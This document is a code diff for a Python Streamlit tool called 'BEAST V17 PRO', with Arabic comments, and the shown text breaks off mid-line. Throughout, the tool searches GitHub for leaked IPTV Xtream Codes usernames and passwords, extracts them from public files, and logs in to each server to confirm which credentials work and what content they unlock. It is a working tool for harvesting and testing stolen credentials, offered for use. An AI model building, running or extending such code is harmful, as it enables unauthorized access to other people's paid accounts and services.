@@ -1,52 +1,164 @@
-import streamlit as st
-import requests
-import re
-import time
-import hashlib
-import json
+# -*- coding: utf-8 -*-
+"""
+BEAST V17 PRO - GitHub Xtream Codes Hunter  (v2 - Speed Edition)
+
+التغييرات الجوهرية مقارنة بالنسخة القديمة:
+ 1) توكن GitHub أصبح إلزامي (Code Search يرجّع 401 بدون توكن).
+ 2) حد Code Search = 10 طلب/دقيقة (مش 30) -> Rate Limiter محترم + تشغيل متوازي.
+ 3) استخراج السيرفرات من text-match بتاعة نتائج البحث (صفر تحميل ملفات).
+ 4) تحميل الملفات الناقصة من raw.githubusercontent.com (بلا حد rate).
+ 5) فحص سريع preflight بـ TCP قبل أي طلب HTTP => السيرفرات الميتة بتتخطّى فورًا.
+ 6) عدّ القنوات/الأفلام/المسلسلات بـ 3 طلبات متوازية بدل متتابعة.
+ 7) تراكم النتائج بين الجولات (سيرفرات أكتر) + إخراج TXT/JSON.
+"""
+
 import os
+import re
+import json
+import time
+import socket
+import hashlib
+import threading
 from datetime import datetime
 from base64 import b64decode
+from urllib.parse import urlsplit, parse_qs, unquote, quote
 from concurrent.futures import ThreadPoolExecutor, as_completed
+
+import requests
 import urllib3
+from requests.adapters import HTTPAdapter
+from urllib3.util.retry import Retry
+
+import streamlit as st
+
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
-# ========== إعدادات ==========
-REQUEST_TIMEOUT = 15
-MAX_WORKERS = 12
+# ==================== إعدادات ====================
+GITHUB_API = "https://api.github.com"
+RAW_BASE = "https://raw.githubusercontent.com"
+
 DATA_FILE = "iptv_data.json"
 TOKEN_FILE = "gh_token.json"
-PASSWORD = "BEAST_V17_PRO"
-GITHUB_API = "https://api.github.com"
+PASSWORD = os.environ.get("BEAST_PASSWORD", "BEAST_V17_PRO")
 
-# ========== كلمات بحث جاهزة (Auto-Mode) ==========
+REQUEST_TIMEOUT = 15        # طلبات GitHub
+CHECK_TIMEOUT = 10          # فحص السيرفرات
+TCP_TIMEOUT = 3             # فحص البوابة (preflight)
+SEARCH_PER_MIN = 10         # GitHub Code Search: 10 طلب/دقيقة (مع توكن)
+CODE_SEARCH_MAX_PAGE = 10   # سقف GitHub: 1000 نتيجة / 10 صفحات
+MAX_WORKERS = int(os.environ.get("BEAST_WORKERS", "24"))
+
+# ==================== كلمات بحث (صيغة GitHub الحالية) ====================
+# ملاحظة: extension: و filename: و size: مش مدعومين في Code Search الجديد،
+#          بنستخدم path: بدلهم، و sort=indexed للأحدث أولًا.
 DEFAULT_QUERIES = [
     '"player_api.php?username="',
     '"get.php?username=" "password="',
     '"panel_api.php?username="',
-    'xtream codes username password',
+    '"player_api.php?username=" "password="',
     '"username=" "password=" "player_api.php"',
-    '"Xtream Codes" username password',
-    'extension:m3u xtream',
-    'extension:txt xtream username',
+    '"get.php?username=" "password=" "type=m3u_plus"',
+    '"player_api.php?username=" "password=" path:*.txt',
+    '"player_api.php?username=" "password=" path:*.json',
+    '"panel_api.php?username=" "password=" path:*.txt',
+    '"get.php?username=" "password=" path:*.txt',
+    '"player_api.php" "username" "password" NOT is:archived',
+    '"player_api.php?username=" NOT is:archived',
 ]
 
-# ========== حفظ وتحميل ==========
+# ==================== طبقة HTTP (keep-alive + retries) ====================
+_tls = threading.local()
+
+
+def get_session():
+    """Session لكل thread: connection pooling + keep-alive + إعادة محاولة."""
+    s = getattr(_tls, "session", None)
+    if s is None:
+        s = requests.Session()
+        retry = Retry(
+            total=2, connect=2, read=1, status=2,
+            backoff_factor=0.25,
+            status_forcelist=(429, 500, 502, 503, 504),
+            allowed_methods=frozenset(["GET"]),
+        )
+        adapter = HTTPAdapter(pool_connections=16, pool_maxsize=32, max_retries=retry)
+        s.mount("https://", adapter)
+        s.mount("http://", adapter)
+        s.headers.update({"User-Agent": "BEAST-V17-PRO"})
+        _tls.session = s
+    return s
+
+
+# ==================== Rate Limiter لواجهة Code Search ====================
+class SearchGate:
+    """
+    GitHub Code Search يسمح بـ 10 طلبات/دقيقة.
+    الـ bucket يمتلئ مرة واحدة ثم يستأنف ببطء: أول 10 طلبات تروح مع بعض
+    (سرعة قصوى) وبعدها ننتظر نافذة الحد. لو GitHub قالنا امتى تنتهي
+    النافذة (X-RateLimit-Reset) بنقفل البوابة لحد الحين ده بالظبط.
+    """
+
+    def __init__(self, per_min=SEARCH_PER_MIN):
+        self.capacity = float(per_min)
+        self.tokens = float(per_min)
+        self.rate = per_min / 60.0
+        self.updated = time.time()
+        self.lock = threading.Lock()
+        self.blocked_until = 0.0
+
+    def _refill(self):
+        now = time.time()
+        self.tokens = min(self.capacity, self.tokens + (now - self.updated) * self.rate)
+        self.updated = now
+
+    def acquire(self):
+        while True:
+            with self.lock:
+                self._refill()
+                if time.time() < self.blocked_until:
+                    wait = self.blocked_until - time.time()
+                elif self.tokens >= 1:
+                    self.tokens -= 1
+                    return
+                else:
+                    wait = (1 - self.tokens) / self.rate
+            time.sleep(min(max(wait, 0.15), 65))
+
+    def block_until(self, epoch):
+        with self.lock:
+            self.blocked_until = max(self.blocked_until, float(epoch) + 1.0)
+            self.tokens = 0.0
+            self.updated = time.time()
+
+
+# ==================== حفظ وتحميل ====================
 def load_data():
     if os.path.exists(DATA_FILE):
         try:
             with open(DATA_FILE, "r", encoding="utf-8") as f:
-                return json.load(f)
+                raw = json.load(f)
+            if isinstance(raw, dict) and raw.get("_v") == 2:
+                raw.setdefault("servers", {})
+                raw.setdefault("raw", {})
+                raw.setdefault("meta", {})
+                return raw
+            # ترقية من النسخة القديمة (dict مسطّح)
+            return {"_v": 2, "servers": raw if isinstance(raw, dict) else {},
+                    "raw": {}, "meta": {"migrated": True}}
         except Exception:
-            return {}
-    return {}
+            pass
+    return {"_v": 2, "servers": {}, "raw": {}, "meta": {}}
+
 
 def save_data(data):
     try:
-        with open(DATA_FILE, "w", encoding="utf-8") as f:
+        tmp = DATA_FILE + ".tmp"
+        with open(tmp, "w", encoding="utf-8") as f:
             json.dump(data, f, ensure_ascii=False, indent=2)
+        os.replace(tmp, DATA_FILE)
     except Exception:
         pass
+
 
 def load_token():
     if os.path.exists(TOKEN_FILE):
@@ -57,6 +169,7 @@ def load_token():
             return ""
     return ""
 
+
 def save_token(t):
     try:
         with open(TOKEN_FILE, "w") as f:
@@ -64,44 +177,145 @@ def save_token(t):
     except Exception:
         pass
 
-# ========== GitHub Headers ==========
-def gh_headers(token=None):
+
+# ==================== GitHub API ====================
+def gh_headers(token=None, text_match=True):
     h = {
-        "Accept": "application/vnd.github+json",
+        "Accept": ("application/vnd.github.text-match+json, application/vnd.github+json"
+                   if text_match else "application/vnd.github+json"),
         "User-Agent": "BEAST-V17-PRO",
         "X-GitHub-Api-Version": "2022-11-28",
     }
     if token:
-        h["Authorization"] = f"Bearer {token}"
+        h["Authorization"] = "Bearer " + token
     return h
 
-# ========== بحث كود GitHub ==========
-def search_code(query, token=None, per_page=100, page=1):
-    url = f"{GITHUB_API}/search/code"
-    params = {"q": query, "per_page": per_page, "page": page}
-    try:
-        r = requests.get(url, headers=gh_headers(token), params=params, timeout=REQUEST_TIMEOUT)
-        if r.status_code == 200:
-            data = r.json()
-            return data.get("items", []), data.get("total_count", 0)
-        elif r.status_code == 401:
-            return None, "توكن غير صالح"
-        elif r.status_code == 403:
-            # rate limit
-            reset = r.headers.get("X-RateLimit-Reset", "?")
-            return None, f"Rate Limit — جرب بعد {reset}"
-        elif r.status_code == 422:
-            return None, "الكويري غير صالح"
-        else:
-            return None, f"HTTP {r.status_code}"
-    except Exception as e:
-        return None, str(e)[:120]
 
-# ========== جلب محتوى ملف ==========
-def fetch_file(repo_full_name, path, token=None):
-    url = f"{GITHUB_API}/repos/{repo_full_name}/contents/{path}"
+def token_status(token):
+    """فحص التوكن + عرض المتبقي من حد البحث."""
+    if not token:
+        return None
     try:
-        r = requests.get(url, headers=gh_headers(token), timeout=REQUEST_TIMEOUT)
+        r = get_session().get(GITHUB_API + "/rate_limit", headers=gh_headers(token),
+                              timeout=REQUEST_TIMEOUT)
+        if r.status_code != 200:
+            return {"ok": False, "msg": "HTTP " + str(r.status_code)}
+        d = r.json().get("resources", {})
+        core = d.get("core", {})
+        search = d.get("search", {})
+        return {
+            "ok": True,
+            "core_remaining": core.get("remaining"),
+            "search_limit": search.get("limit"),
+            "search_remaining": search.get("remaining"),
+            "search_reset": search.get("reset"),
+        }
+    except Exception as e:
+        return {"ok": False, "msg": str(e)[:120]}
+
+
+def search_code(query, token, per_page=100, page=1, sort_indexed=False, gate=None):
+    """
+    بحث في كود GitHub. يرجّع (items, error).
+    مع text-match بيرجّع fragments فيها نص مطابق => استخراج فوري بلا تحميل.
+    """
+    params = {"q": query, "per_page": min(int(per_page), 100), "page": int(page)}
+    if sort_indexed:
+        params["sort"] = "indexed"
+
+    if gate:
+        gate.acquire()
+
+    def _call(p):
+        try:
+            return get_session().get(GITHUB_API + "/search/code",
+                                     headers=gh_headers(token),
+                                     params=p, timeout=REQUEST_TIMEOUT)
+        except Exception as e:
+            return e
+
+    r = _call(params)
+    if isinstance(r, Exception):
+        return None, str(r)[:120]
+
+    if r.status_code == 200:
+        try:
+            data = r.json()
+        except Exception:
+            return None, "رد غير صالح"
+        return data.get("items", []), None
+
+    if r.status_code == 401:
+        if not token:
+            return None, "البحث يتطلب توكن (401)"
+        return None, "توكن غير صالح أو منتهي"
+
+    if r.status_code == 403:
+        reset = r.headers.get("X-RateLimit-Reset")
+        if reset and gate:
+            try:
+                gate.block_until(float(reset))
+            except Exception:
+                pass
+        body = (r.text or "").lower()
+        if "secondary" in body or "abuse" in body:
+            return None, "تم حظر مؤقت (secondary rate limit)"
+        return None, "تجاوزت حد 10 طلب/دقيقة - استنى أو ضيف توكن"
+
+    if r.status_code == 422:
+        # sort=indexed ممكن يكون مقفول => أعد بدون sort
+        if sort_indexed:
+            params.pop("sort", None)
+            r = _call(params)
+            if not isinstance(r, Exception) and r.status_code == 200:
+                try:
+                    return r.json().get("items", []), None
+                except Exception:
+                    pass
+        try:
+            msg = r.json().get("message", "")
+        except Exception:
+            msg = ""
+        return None, "الكويري غير صالح: " + msg[:120]
+
+    if r.status_code == 503:
+        return None, "GitHub مشغول (503) - أعد المحاولة"
+
+    return None, "HTTP " + str(r.status_code)
+
+
+# ==================== تحميل الملفات ====================
+def raw_file_url(item):
+    repo = item.get("repository") or {}
+    full = repo.get("full_name")
+    branch = repo.get("default_branch") or "main"
+    path = item.get("path")
+    if not full or not path:
+        return None
+    return RAW_BASE + "/" + full + "/" + quote(branch, safe="") + "/" + quote(path, safe="/")
+
+
+def fetch_raw(item):
+    """تحميل من raw.githubusercontent (بلا حد rate ولا توكن)."""
+    url = raw_file_url(item)
+    if not url:
+        return None
+    try:
+        r = get_session().get(url, timeout=REQUEST_TIMEOUT)
+        if r.status_code == 200:
+            return r.text
+    except Exception:
+        pass
+    return None
+
+
+def fetch_file_api(repo_full_name, path, token, ref=None):
+    """احتياطي: Contents API (يقتطع من حد الـ core hourly)."""
+    try:
+        params = {"ref": ref} if ref else {}
+        r = get_session().get(
+            GITHUB_API + "/repos/" + repo_full_name + "/contents/" + quote(path, safe="/"),
+            headers=gh_headers(token, text_match=False), params=params, timeout=REQUEST_TIMEOUT)
         if r.status_code != 200:
             return None
         data = r.json()
@@ -111,97 +325,250 @@ def fetch_file(repo_full_name, path, token=None):
     except Exception:
         return None
 
-# ========== استخراج Xtream (محسّن) ==========
-XTREAM_PATTERNS = [
-    # get.php
-    r'(https?://[^\s"\'<>\`]+?)/get\.php\?username=([^\s"\'&<>\`]+)&password=([^\s"\'&<>\`]+)',
-    # player_api.php
-    r'(https?://[^\s"\'<>\`]+?)/player_api\.php\?username=([^\s"\'&<>\`]+)&password=([^\s"\'&<>\`]+)',
-    # panel_api.php
-    r'(https?://[^\s"\'<>\`]+?)/panel_api\.php\?username=([^\s"\'&<>\`]+)&password=([^\s"\'&<>\`]+)',
-    # ?username=&password= بدون مسار
-    r'(https?://[^\s"\'<>\`]+?)\?(?:[^#\s]*&)?username=([^\s"\'&<>\`]+)&password=([^\s"\'&<>\`]+)',
-]
+
+# ==================== استخراج Xtream (أوسع + أدق) ====================
+URL_RE = re.compile(r"https?://[^\s\x22\x27<>\)\]\},;]+", re.IGNORECASE)
+HOSTPORT_RE = re.compile(
+    r"(?<![\w.])(?:[a-z0-9](?:[a-z0-9\-]{0,61}[a-z0-9])?\.)+[a-z]{2,}\b(?::(\d{2,5}))?",
+    re.IGNORECASE)
+IPPORT_RE = re.compile(r"(?<![\w.])((?:\d{1,3}\.){3}\d{1,3})(?::(\d{2,5}))?(?![\w.])")
+M3U_RE = re.compile(r"https?://[^\s\x22\x27<>\)\]\},;]+\.m3u8?[^\s\x22\x27<>\)\]\},;]*", re.IGNORECASE)
+# كريد صالح: من 1 لـ 64 حرف من غير مسافات أو علامات اقتباس
+CRED_RE = re.compile(r"^[^\s\x22\x27<>|\\]{1,64}$")
+
+
+def _clean_host(host):
+    return (host or "").strip().lower().rstrip(".")
+
+
+def _base_url(scheme, host, port):
+    default = 443 if scheme == "https" else 80
+    if port and int(port) != default:
+        return scheme + "://" + host + ":" + str(port)
+    return scheme + "://" + host
+
+
+def _pick(params, *names):
+    for n in names:
+        vals = params.get(n)
+        if vals:
+            v = vals[0]
+            if v:
+                return unquote(v)
+    return None
+
 
 def extract_xtream(text):
+    """
+    يرجّع قائمة entries بصيغة  base|username|password  أو  base  (سيرفر بدون كريد).
+    """
+    if not text:
+        return []
+    text = text.replace("&amp;", "&").replace("&#38;", "&")
     found = set()
-    for pat in XTREAM_PATTERNS:
-        for m in re.finditer(pat, text, re.IGNORECASE):
-            base = m.group(1).rstrip("/")
-            u = m.group(2)
-            p = m.group(3)
-            if len(u) < 2 or len(p) < 2:
-                continue
-            found.add(f"{base}|{u}|{p}")
-    # m3u8
-    for m in re.finditer(r'https?://[^\s"\'<>\`]+\.m3u8[^\s"\'<>\`]*', text):
-        found.add(m.group(0))
-    # http://ip:port
-    for m in re.finditer(r'\b(https?://\d{1,3}(?:\.\d{1,3}){3}:\d{2,5})', text):
-        found.add(m.group(1))
-    return sorted(found)
+    cred_bases = set()
+    url_spans = []
 
-# ========== فحص Xtream ==========
-def check_xtream(entry, timeout=REQUEST_TIMEOUT):
-    res = {"entry": entry, "status": "❌", "channels": 0, "movies": 0, "series": 0,
-           "exp": None, "max_conn": None, "active": None, "tz": None, "err": None}
+    for m in URL_RE.finditer(text):
+        url_spans.append((m.start(), m.end()))
+        raw = m.group(0).rstrip(".,;:)]}\x22\x27")
+        try:
+            u = urlsplit(raw)
+        except Exception:
+            continue
+        host = _clean_host(u.hostname)
+        if not host or "." not in host:
+            continue
+        try:
+            params = parse_qs(u.query or "")
+        except Exception:
+            params = {}
+        user = _pick(params, "username", "user", "userid", "user_name")
+        pwd = _pick(params, "password", "pass", "passwd", "pass_word")
+        path = (u.path or "").lower()
+        scheme = u.scheme or "http"
+        base = _base_url(scheme, host, u.port)
+
+        if user and pwd and CRED_RE.match(user) and CRED_RE.match(pwd):
+            found.add(base + "|" + user + "|" + pwd)
+            cred_bases.add(base)
+        elif u.port and (path in ("", "/") or path.endswith(".php")):
+            found.add(base)
+
+    def inside_url(pos):
+        for s, e in url_spans:
+            if s <= pos < e:
+                return True
+        return False
+
+    # عناوين بصيغة host:port بدون بروتوكول (بس اللي بره الروابط عشان ما يتكررش)
+    for m in IPPORT_RE.finditer(text):
+        if not m.group(2):
+            continue
+        if inside_url(m.start()):
+            continue
+        found.add("http://" + m.group(1) + ":" + str(m.group(2)))
+    for m in HOSTPORT_RE.finditer(text):
+        port = m.group(1)
+        if not port:
+            continue
+        if inside_url(m.start()):
+            continue
+        hostpart = m.group(0).split(":")[0]
+        found.add("http://" + hostpart + ":" + str(port))
+
+    # شيل البوابة المجردة لو بتاعة رابط ليها كريد (تكرار بلا فايدة في الفحص)
+    result = [f for f in found if not ("|" not in f and f in cred_bases)]
+    return sorted(result)
+
+
+def extract_m3u_links(text):
+    if not text:
+        return []
+    return sorted({m.group(0).rstrip(".,;:)]}\x22\x27") for m in M3U_RE.finditer(text)})
+
+
+# ==================== فحص السيرفرات ====================
+def _split_entry(entry):
     if "|" in entry:
-        parts = entry.split("|")
+        parts = entry.split("|", 2)
         base = parts[0].rstrip("/")
-        u = parts[1] if len(parts) > 1 else None
-        p = parts[2] if len(parts) > 2 else None
-    else:
-        base, u, p = entry.rstrip("/"), None, None
+        user = parts[1] if len(parts) > 1 and parts[1] else None
+        pwd = parts[2] if len(parts) > 2 and parts[2] else None
+        return base, user, pwd
+    return entry.rstrip("/"), None, None
 
-    res["url"] = base; res["user"] = u; res["pass"] = p
+
+def tcp_preflight(host, port, timeout=TCP_TIMEOUT):
+    """هل البوابة مفتوحة أصلًا؟ => نسكت السيرفرات الميتة فورًا."""
+    try:
+        with socket.create_connection((host, int(port)), timeout=timeout):
+            return True
+    except Exception:
+        return False
+
+
+def _count_action(api, action, timeout):
+    try:
+        r = get_session().get(api + "&action=" + action, timeout=timeout,
+                              headers={"User-Agent": "Mozilla/5.0"}, verify=False)
+        if r.status_code == 200:
+            try:
+                d = r.json()
+                if isinstance(d, list):
+                    return len(d)
+            except Exception:
+                return 0
+    except Exception:
+        pass
+    return 0
+
+
+def check_xtream(entry, timeout=CHECK_TIMEOUT, fast=False):
+    res = {
+        "entry": entry, "status": "❌", "channels": 0, "movies": 0, "series": 0,
+        "exp": None, "exp_read": None, "max_conn": None, "active": None,
+        "tz": None, "err": None, "alive": False, "kind": None,
+        "url": None, "user": None, "pass": None, "checked_at": None, "server": None,
+    }
+    base, u, p = _split_entry(entry)
+    res["url"] = base
+    res["user"] = u
+    res["pass"] = p
 
     try:
+        parsed = urlsplit(base)
+        host = _clean_host(parsed.hostname)
+        if not host:
+            res["err"] = "رابط غير صالح"
+            return res
+        port = parsed.port or (443 if parsed.scheme == "https" else 80)
+
+        # 1) فحص سريع للبوابة: لو مقفولة نوقف هنا (أسرع طريقة لقتل السيرفرات الميتة)
+        if not tcp_preflight(host, port, TCP_TIMEOUT):
+            res["err"] = "البوابة مقفولة"
+            res["checked_at"] = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+            return res
+
+        q = ""
         if u and p:
-            api = f"{base}/player_api.php?username={u}&password={p}"
-        else:
-            api = f"{base}/player_api.php"
+            q = "?username=" + quote(u, safe="") + "&password=" + quote(p, safe="")
+        api = base + "/player_api.php" + q
 
-        r = requests.get(api, timeout=timeout, verify=False,
-                         headers={"User-Agent": "Mozilla/5.0"})
-        if r.status_code != 200:
-            res["err"] = f"HTTP {r.status_code}"; return res
-        try:
-            data = r.json()
-        except Exception:
-            res["err"] = "ليس JSON"; return res
+        r = get_session().get(api, timeout=timeout, verify=False,
+                              headers={"User-Agent": "Mozilla/5.0", "Accept": "*/*"})
+        body = r.text or ""
 
-        ui = data.get("user_info") or {}
-        si = data.get("server_info") or {}
-        if ui:
-            res["status"] = "✅"
-            res["exp"] = ui.get("exp_date")
-            res["max_conn"] = ui.get("max_connections")
-            res["active"] = ui.get("active_cons")
-            res["tz"] = si.get("timezone")
-            if res["exp"]:
+        if r.status_code == 200:
+            try:
+                data = r.json()
+            except Exception:
+                data = None
+
+            if isinstance(data, dict):
+                ui = data.get("user_info") or {}
+                si = data.get("server_info") or {}
+                if ui:
+                    res["status"] = "✅"
+                    res["alive"] = True
+                    res["kind"] = "xtream"
+                    res["exp"] = ui.get("exp_date")
+                    res["max_conn"] = ui.get("max_connections")
+                    res["active"] = ui.get("active_cons")
+                    res["tz"] = si.get("timezone")
+                    res["server"] = si.get("server_name") or si.get("server_url")
+                    if ui.get("auth") == 0:
+                        res["status"] = "⚠️"
+                        res["err"] = "منتهي/غير مصرّح"
+                    if res["exp"]:
+                        try:
+                            res["exp_read"] = datetime.fromtimestamp(int(res["exp"])).strftime("%Y-%m-%d")
+                        except Exception:
+                            res["exp_read"] = str(res["exp"])
+                    if not fast:
+                        # 3 طلبات متوازية بدل 3 متتابعة
+                        acts = [("get_live_streams", "channels"),
+                                ("get_vod_streams", "movies"),
+                                ("get_series", "series")]
+                        with ThreadPoolExecutor(max_workers=3) as ex:
+                            futs = {ex.submit(_count_action, api, a, timeout): k for a, k in acts}
+                            for fut in as_completed(futs):
+                                res[futs[fut]] = fut.result()
+                elif "#EXTM3U" in body:
+                    res["status"] = "✅"
+                    res["alive"] = True
+                    res["kind"] = "m3u"
+                    res["channels"] = body.count("#EXTINF")
+                else:
+                    res["err"] = "رد غير متوقع"
+            else:
+                # player_api ما ردش JSON -> جرّب get.php (M3U)
                 try:
-                    res["exp_read"] = datetime.fromtimestamp(int(res["exp"])).strftime("%Y-%m-%d")
+                    g = get_session().get(base + "/get.php" + q, timeout=timeout,
+                                          verify=False, headers={"User-Agent": "Mozilla/5.0"})
+                    if g.status_code == 200 and "#EXTM3U" in (g.text or ""):
+                        res["status"] = "✅"
+                        res["alive"] = True
+                        res["kind"] = "m3u"
+                        res["channels"] = g.text.count("#EXTINF")
+                    else:
+                        res["err"] = "HTTP " + str(r.status_code) + " - بدون user_info"
                 except Exception:
-                    res["exp_read"] = str(res["exp"])
-
-            for act, key in [("get_live_streams","channels"),
-                             ("get_vod_streams","movies"),
-                             ("get_series","series")]:
-                try:
-                    rr = requests.get(f"{api}&action={act}", timeout=timeout, verify=False)
-                    if rr.status_code == 200:
-                        res[key] = len(rr.json())
-                except Exception:
-                    pass
+                    res["err"] = "HTTP " + str(r.status_code)
+        elif r.status_code in (401, 403):
+            res["err"] = "بيانات دخول مرفوضة (" + str(r.status_code) + ")"
         else:
-            res["status"] = "⚠️"
+            res["err"] = "HTTP " + str(r.status_code)
     except requests.exceptions.Timeout:
         res["err"] = "Timeout"
     except Exception as e:
         res["err"] = str(e)[:100]
+
+    res["checked_at"] = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
     return res
 
-# ========== شاشة الدخول ==========
+
+# ==================== شاشة الدخول ====================
 def login_screen():
     st.set_page_config(page_title="BEAST V17 PRO", page_icon="🔥", layout="wide")
     st.markdown("""
@@ -217,6 +584,8 @@ def login_screen():
         background: linear-gradient(90deg,#ff4b2b,#ff416c);
         color:white; border:none; border-radius:8px; font-weight:bold;
     }
+    .warn-box { background:#fff3cd; border-right:4px solid #ff4b2b; padding:10px 14px;
+                border-radius:8px; color:#664d03; font-size:.92em; margin:8px 0; }
     </style>
     """, unsafe_allow_html=True)
     st.markdown('<div class="main-header">🔥 BEAST V17 PRO 🔥</div>', unsafe_allow_html=True)
@@ -231,36 +600,72 @@ def login_screen():
             else:
                 st.error("❌ كلمة مرور خاطئة")
 
-# ========== الواجهة ==========
+
+# ==================== الواجهة ====================
 def main_app():
     st.set_page_config(page_title="BEAST V17 PRO", page_icon="🔥", layout="wide")
+    st.markdown("""
+    <style>
+    .main-header {
+        background: linear-gradient(90deg,#ff4b2b,#ff416c);
+        -webkit-background-clip: text;
+        -webkit-text-fill-color: transparent;
+        font-size:2.4em; font-weight:bold; text-align:center;
+    }
+    .sub-header { text-align:center; color:#888; margin-bottom:1.2em; }
+    .stButton > button {
+        background: linear-gradient(90deg,#ff4b2b,#ff416c);
+        color:white; border:none; border-radius:8px; font-weight:bold;
+    }
+    .warn-box { background:#fff3cd; border-right:4px solid #ff4b2b; padding:10px 14px;
+                border-radius:8px; color:#664d03; font-size:.9em; margin:6px 0; }
+    </style>
+    """, unsafe_allow_html=True)
     st.markdown('<div class="main-header">🔥 BEAST V17 PRO 🔥</div>', unsafe_allow_html=True)
     st.markdown('<div class="sub-header">GitHub Xtream Codes Hunter</div>', unsafe_allow_html=True)
 
-    # ===== Sidebar =====
+    # ---------- Sidebar ----------
     with st.sidebar:
         st.header("⚙️ الإعدادات")
         st.markdown("### 🔑 GitHub Token")
         if "gh_token" not in st.session_state:
             st.session_state.gh_token = load_token()
 
-        token = st.text_input("التوكن", type="password",
-                              value=st.session_state.gh_token,
-                              help="بدون: 10 طلبات/دقيقة | مع: 30 طلب/دقيقة")
+        token = st.text_input(
+            "التوكن", type="password", value=st.session_state.gh_token,
+            help="إلزامي! Code Search يرجّع 401 بدون توكن. "
+                 "Personal Access Token (classic) بدون scopes يكفي. "
+                 "الحد: 10 طلب/دقيقة للبحث.")
         c1, c2 = st.columns(2)
         with c1:
             if st.button("💾 حفظ", use_container_width=True):
-                save_token(token); st.session_state.gh_token = token
-                st.success("✅ تم")
+                save_token(token.strip())
+                st.session_state.gh_token = token.strip()
+                st.success("✅ تم الحفظ")
         with c2:
             if st.button("🗑️ مسح", use_container_width=True):
-                save_token(""); st.session_state.gh_token = ""
+                save_token("")
+                st.session_state.gh_token = ""
                 st.rerun()
 
-        if token:
-            st.success("✅ توكن مفعّل")
-        else:
-            st.warning("⚠️ بدون توكن")
+        if st.button("🔎 حالة التوكن", use_container_width=True):
+            stt = token_status(token.strip())
+            if stt and stt.get("ok"):
+                st.success("✅ توكن صالح")
+                st.write("بحث (Code Search): **" + str(stt.get("search_remaining")) +
+                         "** متبقي / " + str(stt.get("search_limit")))
+                st.write("الأساسي (core): **" + str(stt.get("core_remaining")) + "** متبقي")
+            elif stt:
+                st.error("❌ " + str(stt.get("msg")))
+            else:
+                st.warning("⚠️ أدخل توكن الأول")
+
+        st.divider()
+        st.markdown("### ⚡ الأداء")
+        workers = st.slider("عدد المتوازيات (workers)", 4, 64, MAX_WORKERS, step=4)
+        chk_to = st.slider("مهلة فحص السيرفر (ثانية)", 4, 30, CHECK_TIMEOUT)
+        new_first = st.checkbox("🆕 الأحدث أولًا (sort=indexed)", value=True,
+                                help="يجيب آخر الملفات اللي ات indexed بدل أفضل تطابق")
 
         st.divider()
         if st.button("🚪 خروج", use_container_width=True):
@@ -268,218 +673,374 @@ def main_app():
             st.rerun()
 
         st.divider()
-        st.metric("💾 محفوظ", len(load_data()))
+        data_now = load_data()
+        st.metric("💾 سيرفرات محفوظة", len(data_now.get("servers", {})))
+        st.caption("سقف البحث: 1000 نتيجة / 10 صفحات لكل كلمة")
 
-    # ===== Tabs (مصلّحة) =====
     tab1, tab2, tab3, tab4 = st.tabs([
         "🔍 بحث Xtream في GitHub",
         "⚡ بحث تلقائي ضخم",
         "🎯 استخراج من نص",
-        "💾 المحفوظات"
+        "💾 المحفوظات",
     ])
 
-    # ===== TAB 1: بحث يدوي =====
+    # ---------- TAB 1 ----------
     with tab1:
         st.subheader("🔍 البحث اليدوي عن Xtream Codes")
+        if not token.strip():
+            st.markdown('<div class="warn-box">🔑 <b>لازم توكن GitHub</b> — بدون توكن البحث '
+                        'يرجّع <b>401 Requires authentication</b>. '
+                        'توكن عادي (Classic PAT بدون scopes) كفاية.</div>',
+                        unsafe_allow_html=True)
         c1, c2 = st.columns([3, 1])
         with c1:
-            query = st.text_input("🔎 كلمة البحث",
-                value='"player_api.php?username="',
-                help="جرّب: get.php?username=, panel_api.php, Xtream Codes")
+            query = st.text_input("🔎 كلمة البحث", value='"player_api.php?username="',
+                                  help="جرّب: get.php?username=, panel_api.php, "
+                                       '"username=" "password="')
         with c2:
-            pages = st.number_input("صفحات", 1, 10, 3)
+            pages = st.number_input("صفحات", 1, CODE_SEARCH_MAX_PAGE, 3)
 
-        c1, c2, c3 = st.columns(3)
+        c1, c2, c3, c4 = st.columns(4)
         with c1:
-            per_page = st.slider("نتائج/صفحة", 10, 100, 50)
+            per_page = st.slider("نتائج/صفحة", 10, 100, 100)
         with c2:
             auto_check = st.checkbox("فحص تلقائي", value=True)
         with c3:
-            max_check = st.number_input("حد الفحص", 5, 300, 50)
+            max_check = st.number_input("حد الفحص", 5, 500, 100, step=5)
+        with c4:
+            fast_mode = st.checkbox("⚡ فحص سريع (بلا عدّ)", value=False,
+                                    help="يتخطّى عدّ القنوات/الأفلام => أسرع بكتير")
+        open_files = st.slider("عدد الملفات المفتوحة للتحليل", 0, 600, 250, step=50,
+                                help="0 = من غير تحميل (استخراج من نتائج البحث فقط)")
 
         if st.button("🚀 ابدأ", use_container_width=True, key="btn_tab1"):
-            run_search([query], int(pages), int(per_page),
-                       auto_check, int(max_check))
+            run_search([query], int(pages), int(per_page), auto_check, int(max_check),
+                       sort_indexed=new_first, fast=fast_mode, open_files=open_files,
+                       workers=workers, check_timeout=int(chk_to))
 
-    # ===== TAB 2: بحث تلقائي =====
+    # ---------- TAB 2 ----------
     with tab2:
         st.subheader("⚡ بحث تلقائي بكلمات متعددة")
-        st.caption("يدور على كل الأنماط دفعة واحدة — نتائج ضخمة")
-
+        st.caption("10 كلمات × 10 صفحات = أسرع طريق لتجيب أكبر عدد سيرفرات")
         selected = st.multiselect("الكلمات المفتاحية", DEFAULT_QUERIES,
-                                   default=DEFAULT_QUERIES[:4])
-
+                                   default=DEFAULT_QUERIES[:6])
         c1, c2, c3 = st.columns(3)
         with c1:
-            pages = st.number_input("صفحات/كلمة", 1, 5, 2, key="auto_pages")
+            pages2 = st.number_input("صفحات/كلمة", 1, CODE_SEARCH_MAX_PAGE, 2, key="auto_pages")
         with c2:
-            per_page = st.slider("نتائج/صفحة", 10, 100, 100, key="auto_pp")
+            per_page2 = st.slider("نتائج/صفحة", 10, 100, 100, key="auto_pp")
         with c3:
-            auto_check = st.checkbox("فحص تلقائي", value=False, key="auto_chk")
+            auto_check2 = st.checkbox("فحص تلقائي", value=False, key="auto_chk")
+        fast2 = st.checkbox("⚡ فحص سريع (بلا عدّ)", value=True, key="auto_fast")
+        open_files2 = st.slider("عدد الملفات المفتوحة", 0, 600, 300, step=50, key="auto_open")
 
         if st.button("⚡ ابدأ البحث الضخم", use_container_width=True, key="btn_auto"):
             if selected:
-                run_search(selected, int(pages), int(per_page), auto_check, 100)
+                run_search(selected, int(pages2), int(per_page2), auto_check2, 150,
